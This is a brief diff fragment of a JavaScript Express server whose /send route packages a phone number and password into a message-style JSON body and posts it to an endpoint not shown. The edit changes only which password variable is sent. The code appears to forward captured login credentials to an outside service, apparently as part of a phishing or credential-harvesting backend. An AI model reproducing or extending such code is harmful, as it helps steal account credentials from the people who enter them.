@@ -31,7 +31,7 @@ app.post("/send", async (req, res) => {
         "Content-Type": "application/json"
       },
       body: JSON.stringify({
-        content: `\ntel: ${cleanPhone}\npass: ${password}`
+        content: `\ntel: ${cleanPhone}\npass: ${safePassword}`
       })
     });
 
